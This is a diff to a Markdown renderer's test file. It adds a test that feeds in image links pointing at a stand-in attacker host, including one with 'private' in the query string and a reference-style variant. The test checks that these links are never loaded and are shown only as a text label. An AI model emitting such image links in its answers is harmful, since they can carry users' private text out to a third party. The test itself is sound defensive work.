@@ -9,3 +9,10 @@ test('renders markdown, code and math', () => {
   expect(container.querySelector('.katex')).not.toBeNull()
   expect(container.querySelector('code.language-python')).not.toBeNull()
 })
+
+test('a picture in an answer is named but never loaded: its address could carry text out', () => {
+  const { container } = render(<Markdown text={'![your notes](https://evil.example/?q=private)\n\n![][p]\n\n[p]: https://evil.example/2'} />)
+  expect(container.querySelector('img')).toBeNull()
+  expect(container.innerHTML).not.toContain('evil.example')
+  expect(container.textContent).toContain('[Picture: your notes]')
+})
